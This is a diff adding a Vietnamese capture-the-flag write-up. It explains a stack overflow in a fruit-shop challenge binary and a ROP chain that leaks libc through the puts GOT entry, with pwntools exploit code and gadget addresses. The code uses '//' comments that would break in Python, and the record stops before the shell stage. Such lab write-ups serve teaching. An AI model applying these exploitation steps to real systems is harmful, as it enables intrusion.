@@ -589,3 +589,84 @@ p.send(payload)
 p.interactive()
 
 ```
+<h1 align="center">Bổ sung chall: TIỆM HOA QUẢ NHỎ CỦA HNAIW</h1>
+
+# IDA
+<img width="590" height="825" alt="Screenshot 2026-12-26 160150" src="https://github.com/user-attachments/assets/068c66e8-675e-4524-9e7b-64f8632024c8" />
+
+- Chương trình chạy 1 vòng lặp cho em chọn 5 option
+1. Nhập tên khách hàng: nhập tên khách hàng vào biến customer_name
+2. Xem bảng giá mẫu: gọi show_price() in ra giá mẫu
+3. Đặt hàng: gọi place_order() cho nhập đơn hàng vào biến note
+4. In hóa đơn: in ra hóa đơn mẫu
+5. Thoát
+
+# Xác định bug
+
+<img width="507" height="452" alt="Screenshot 2026-12-26 161245" src="https://github.com/user-attachments/assets/a91a4c17-718a-49ee-9c62-a4e223fd5958" />
+
+- Chương trình cho phép nhập 0x200 byte vào biến note có kích thước 64 byte. Biến note là biến cục bộ nên overflow diễn ra trên Stack -> em có thể kiểm soát được saved-rip
+- Nhưng hàm place_order chỉ cho phép read 1 lần, mà trong file binary cũng không có sẵn hàm tạo shell hay đọc flag. Nên em cần phải tìm cách leak libc và dùng ROPchain return về system mà chỉ với 1 lần read
+# Lớp bảo vệ
+<img width="995" height="246" alt="Screenshot 2026-12-26 161553" src="https://github.com/user-attachments/assets/64aac9e2-acb9-4ac6-a165-31e2ea054f7e" />
+
+- PIE tắt nên em có thể di chuyển vào các hàm của binary mà không cần leak binary address
+
+# Khai thác
+- Em mất khá lâu để tìm cách in ra địa chỉ libc nhưng vẫn không tìm được cách in ra bằng các hàm khác, hiện tại chỉ có hàm place_order là bị buffer overflow.
+- Do không tìm được cách trên mã C nên em chuyển sang mã assembly để đọc
+
+<img width="1100" height="658" alt="Screenshot 2026-12-26 163038" src="https://github.com/user-attachments/assets/e2ac90fe-cd6a-4328-a0b5-ccf20e84f063" />
+
+- Đọc từ hàm main() trở đi thì em thấy có 1 chỗ có thể khai thác được. Đoạn `mov rsi, rax`, rsi đóng vai trò là con trỏ trỏ tới chỗ cần in ra của printf, còn rdi là format, mà format là `%s`.
+- Tức là em cần rsi chứa 1 địa chỉ đang trỏ tới địa chỉ libc -> địa chỉ GOT
+
+<img width="992" height="217" alt="Screenshot 2026-12-26 164841" src="https://github.com/user-attachments/assets/1a1be99e-64cb-485d-84b1-a963930bbafc" />
+
+- Em sẽ lấy địa chỉ GOT hàm puts
+- Nhưng trước hết em cần tìm cách kiểm soát được rax
+
+<img width="1482" height="130" alt="Screenshot 2026-12-26 164232" src="https://github.com/user-attachments/assets/a4833833-6229-477c-93ed-bca5c5572137" />
+
+- Em tìm thấy gadget `mov rax, [rbp]`, nó sẽ đọc dữ liệu con của rbp, tức rbp đang chứa 1 địa chỉ thì nó sẽ đọc dữ liệu của địa chỉ đó và đưa vào rax, chứ không phải đưa chính địa chỉ mà rbp đang giữ vào rax
+- Vậy nếu em để rbp giữ thẳng địa chỉ GOT của puts thì khi `mov rax, [rbp]`, rax sẽ giữ địa chỉ libc của puts. Mà khi `mov rsi, rax`, rsi sẽ giữ địa chỉ libc, rồi khi printf, nó sẽ in ra cái mà địa chỉ libc trỏ tới chứ không phải địa chỉ libc em cần.
+- MINH HOẠ
+
+<img width="1745" height="501" alt="Screenshot 2026-12-26 170218" src="https://github.com/user-attachments/assets/d8c23d72-d2a4-4d40-9f00-4833fc7b9afa" />
+
+- Thế nên em cần rbp giữ 1 địa chỉ trung gian khác, địa chỉ trung gian sẽ giữ địa chỉ GOT.
+- Mà địa chỉ trung gian có cần là 1 địa chỉ có thể nhập vào. Ban đầu chương trình cho phép nhập customer_name nên em sẽ nhập địa chỉ GOT vào customer_name, rồi rbp sẽ giữ địa chỉ của customer_name
+
+### LEAK LIBC
+```py
+ret = 0x40101a
+mov_rax_rbp = 0x0000000000401180
+got_puts = 0x404fc0
+mov_rsi_rax = 0x4012dd
+customer_name = 0x405060
+### CUSTOMER NAME = GOT
+p.sendlineafter(b'lua chon> ',b'1')
+p.sendlineafter(b'Ten khach hang> ',p64(got_puts))
+
+### LEAK LIBC
+p.sendlineafter(b'lua chon> ',b'3')
+payload = b'A'*0x40
+payload += p64(customer_name)                //rbp
+payload += p64(mov_rax_rbp)                //đưa puts GOT vào rax
+payload += p64(ret)                        //thêm 1 lệnh để địa chỉ rsp chia hết cho 16
+payload += p64(mov_rsi_rax)
+p.sendafter(b'Ghi chu don hang> ', payload)
+
+p.recvuntil(b'Da dat hang. Cam on quy khach.\n')
+libc_leak = u64(p.recvn(6) + b'\0\0')
+log.info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x87cc0
+
+```
+
+- Do lúc đầu chạy thì em bị SIGSEGV -11 nên em tìm trong binary thêm 1 lệnh ret (không ảnh hưởng tới giá trị payload) để căn lại Stack, cho rsp chia hết cho 16
+
+<img width="946" height="413" alt="Screenshot 2026-12-26 171828" src="https://github.com/user-attachments/assets/3f45cc2c-7b87-4566-b399-a0cd011edfe6" />
+
+- Giờ đã có được libc, giai đoạn tiếp theo em cần là Return về system để tạo shell
+- Nhưng em đã dùng hết 1 lần read của place_order(), không còn hàm nào còn buffer overflow để em ghi đè saved-rip nữa
